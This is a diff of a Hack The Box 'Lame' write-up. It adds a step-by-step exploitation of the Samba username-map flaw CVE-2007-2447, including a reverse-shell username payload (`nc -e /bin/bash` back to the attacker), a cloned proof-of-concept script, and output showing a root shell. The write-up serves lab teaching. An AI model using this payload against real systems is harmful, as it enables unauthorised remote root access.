@@ -532,19 +532,109 @@ searchsploit -x 16320
 File Type: Ruby script, ASCII text
 ```
 
-There it is: CVE-2007-2447. The reference gave me a useful lead, but I still needed to check the observed result before treating it as confirmed.
+There it is: CVE-2007-2447. The Exploit-DB entry points to a Metasploit module, but I don't want to rely on Metasploit for these writeups if I can understand and reproduce the technique another way.
 
 ### What Does the Exploit Actually Do?
 
-CVE-2007-2447 concerns Samba's username map script functionality. When this feature is enabled, Samba can pass a supplied username to an external script to map it to a local account. In affected versions and configurations, unsafe handling of that input can result in unintended command execution during authentication.
+To inspect the actual payload mechanics without opening Metasploit, I pulled the exploit source via `searchsploit -x unix/remote/16320.rb` .
 
-The reported Samba version made this a plausible lead, but a version banner alone could not confirm the vulnerable configuration. I checked the lab result separately before treating the finding as verified.
+```shell-session
+[...]
+username = "/=`nohup " + payload.encoded + "`"
+simple.client.session_setup_ntlmv1(username, ...)
+[...]
+```
+With the mechanics clear, I searched for a standalone Python proof of concept that avoids Metasploit overhead and came across [Rushikesh-a-Bhujbal/CVE-2007-2447](https://github.com/rushikesh-a-bhujbal/CVE-2007-2447). Before running anything against the lab, I did a quick read-through of the script to confirm how it handles the payload and listener parameters.
 
-### Understanding the Lab Result
 
-In my authorized lab session, the attempt yielded a shell. The subsequent identity check reported `uid=0(root) gid=0(root)`. That observation confirmed root access on this machine; it did not follow merely from the service banner.
+```shell-session
+git clone https://github.com/rushikesh-a-bhujbal/CVE-2007-2447.git
+cd CVE-2007-2447
+```
+>The proof of concept uses the Impacket library. It ran in my lab environment without any additional dependency installation.
 
-No separate privilege escalation step was needed in this run because the vulnerable Samba process already executed with root privileges.
+The important configuration:
+
+```shell-session
+kali_ip = "YOUR_KALI_IP"
+target_ip = "TARGET_IP"
+target_port = 445
+listening_port = 4444
+```
+### Understanding Why This Exploit Works
+
+Before running the exploit, I wanted to understand what makes this particular username dangerous.
+
+CVE-2007-2447 affects Samba's username map script functionality. When this feature is enabled, Samba can pass a supplied username to an external script to map it to a local account.
+
+In vulnerable versions, the username isn't handled safely. Special characters can be interpreted by the shell, allowing an attacker to inject operating system commands.
+
+Let's look at the payload:
+
+```shell-session
+username = f"/=`nohup nc -e /bin/bash {kali_ip} {listening_port}`"
+```
+
+Here's what matters:
+
+
+| Component | Explanation |
+|---|---|
+| `/=` | Part of the crafted username used to trigger the vulnerable behavior. |
+| Backticks (`` ` ``) | Tell the shell to execute the command inside them. |
+| `nohup` | Runs the command without terminating it when a hangup signal is received. |
+| `nc -e /bin/bash` | Uses Netcat to launch a Bash shell over the connection. |
+| `{kali_ip}` | The IP address of my Kali machine. |
+| `{listening_port}` | The port where the Python exploit is waiting for a connection. |
+
+The important part is that Samba processes the malicious username during authentication. The injected command can execute before a successful login is required.
+
+On Lame, the vulnerable Samba process executes the command with root privileges. That's why the resulting reverse shell runs as root, without any additional privilege escalation.
+
+This is a good example of why a seemingly simple authentication request can become a remote code execution vulnerability.
+
+This script listens on port 4444, then attempts an SMB login with a username containing a command that asks the target to connect back to Kali.
+
+First, I checked my HTB VPN address:
+
+```shell-session
+ip -4 addr show tun0
+4: tun0: <POINTOPOINT,MULTICAST,NOARP,UP,LOWER_UP> mtu 1500 qdisc fq_codel state UNKNOWN group default qlen 500
+    inet 10.10.15.54/23 scope global tun0
+       valid_lft forever preferred_lft forever
+```
+
+
+Then I edited main.py to use the addresses from this session:
+
+
+```shell-session
+kali_ip = "10.10.15.54"
+target_ip = "10.129.12.112"
+```
+> No separate nc -lvnp 4444 is needed here: the Python script starts its own listener.
+
+Time to see whether the theory works.
+
+```shell-session
+python3 main.py
+[*] Listening on port 4444...
+[+] Payload sent. Waiting for shell...
+[+] Shell received from ('10.129.12.112', 41710)
+> 
+```
+Wait. We got a shell? Let's check who we are.
+
+```shell-session
+> whoami
+root
+> id
+uid=0(root) gid=0(root)
+```
+
+Root. Just like that. :)
+
+> No separate privilege escalation was needed. The command executed through the vulnerable Samba service gave us a shell running as root.
 
 ### Finding the Flags
 
